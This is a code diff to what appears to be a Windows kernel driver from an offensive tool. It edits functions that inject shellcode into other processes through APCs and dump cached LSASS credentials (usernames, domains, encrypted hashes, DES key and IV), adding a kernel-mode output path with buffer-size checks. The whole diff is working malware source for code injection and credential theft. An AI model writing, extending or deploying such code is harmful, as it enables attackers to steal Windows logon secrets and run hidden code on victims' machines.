@@ -307,7 +307,8 @@ NTSTATUS MemoryHandler::InjectShellcodeAPC(_In_ IoctlShellcodeInfo& shellcodeInf
 
 		dataSize = isInjectedDll ? shellcodeInformation.Parameter1Size : shellcodeInformation.ShellcodeSize;
 		remoteData = isInjectedDll ? shellcodeInformation.Parameter1 : shellcodeInformation.Shellcode;
-		status = WriteProcessMemory(remoteData, targetProcess, remoteAddress, dataSize, UserMode);
+		status = WriteProcessMemory(remoteData, targetProcess, remoteAddress, dataSize,
+			isInjectedDll ? UserMode : KernelMode);
 
 		if (!NT_SUCCESS(status))
 			break;
@@ -1153,13 +1154,17 @@ NTSTATUS MemoryHandler::DumpCredentials(_Out_ IoctlCredentialsInfoSize* allocati
 * @status		   [NTSTATUS]					   -- Whether successfuly got the sizes or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
-NTSTATUS MemoryHandler::GetCredentialsSize(_Inout_ IoctlCredentialsSize* credentialsSize) {
+NTSTATUS MemoryHandler::GetCredentialsSize(_Inout_ IoctlCredentialsSize* credentialsSize,
+	_In_ KPROCESSOR_MODE outputMode, _In_ SIZE_T capacity) {
 	if (!credentialsSize)
 		return STATUS_INVALID_PARAMETER;
+	AutoLock lock(cachedLsassInfo.Lock);
+	if (outputMode == KernelMode && capacity < cachedLsassInfo.Count)
+		return STATUS_BUFFER_TOO_SMALL;
 
 	MemoryGuard credentialGuard(credentialsSize,
 		static_cast<ULONG>(sizeof(IoctlCredentialsSize) * cachedLsassInfo.Count),
-		UserMode);
+		outputMode);
 
 	if (!credentialGuard.IsValid())
 		return STATUS_INVALID_PARAMETER;
@@ -1338,24 +1343,24 @@ NTSTATUS MemoryHandler::GetLsassMetadata(_In_ ULONG lsassPid) {
 * @status	 [NTSTATUS]			 -- Whether successfuly sent or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
-NTSTATUS MemoryHandler::GetCredentials(_Inout_ IoctlCredentialsInformation* credentials) {
+NTSTATUS MemoryHandler::GetCredentials(_Inout_ IoctlCredentialsInformation* credentials,
+	_In_ KPROCESSOR_MODE outputMode) {
 	SIZE_T bytesWritten = 0;
 	SIZE_T i = 0;
 	NTSTATUS status = STATUS_SUCCESS;
 	PEPROCESS currentProcess = PsGetCurrentProcess();
 
+	AutoLock lock(cachedLsassInfo.Lock);
 	if (!credentials ||
 		credentials->Count != cachedLsassInfo.Count ||
 		credentials->DesKey.Size != cachedLsassInfo.DesKey.Size ||
 		credentials->Iv.Size != cachedLsassInfo.Iv.Size)
 		return STATUS_INVALID_PARAMETER;
-	AutoLock lock(cachedLsassInfo.Lock);
-
-	MemoryGuard desKeyGuard(credentials->DesKey.Data, cachedLsassInfo.DesKey.Size, UserMode);
-	MemoryGuard ivGuard(credentials->Iv.Data, cachedLsassInfo.Iv.Size, UserMode);
+	MemoryGuard desKeyGuard(credentials->DesKey.Data, cachedLsassInfo.DesKey.Size, outputMode);
+	MemoryGuard ivGuard(credentials->Iv.Data, cachedLsassInfo.Iv.Size, outputMode);
 	MemoryGuard credentialGuard(credentials->Creds, 
 		static_cast<ULONG>(sizeof(IoctlCredentials) * cachedLsassInfo.Count), 
-		UserMode);
+		outputMode);
 
 	if (!desKeyGuard.IsValid() || !credentialGuard.IsValid() || !ivGuard.IsValid())
 		return STATUS_INVALID_ADDRESS;
@@ -1383,6 +1388,13 @@ NTSTATUS MemoryHandler::GetCredentials(_Inout_ IoctlCredentialsInformation* cred
 		return status;
 
 	for (i = 0; i < credentials->Count; i++) {
+		if (outputMode == KernelMode &&
+			(credentials->Creds[i].Username.MaximumLength < cachedLsassInfo.Creds[i].Username.MaximumLength ||
+			 credentials->Creds[i].Domain.MaximumLength < cachedLsassInfo.Creds[i].Domain.MaximumLength ||
+			 credentials->Creds[i].EncryptedHash.MaximumLength < cachedLsassInfo.Creds[i].EncryptedHash.MaximumLength)) {
+			status = STATUS_BUFFER_TOO_SMALL;
+			break;
+		}
 		credentials->Creds[i].Username.Length = cachedLsassInfo.Creds[i].Username.Length;
 		credentials->Creds[i].Username.MaximumLength = cachedLsassInfo.Creds[i].Username.MaximumLength;
 
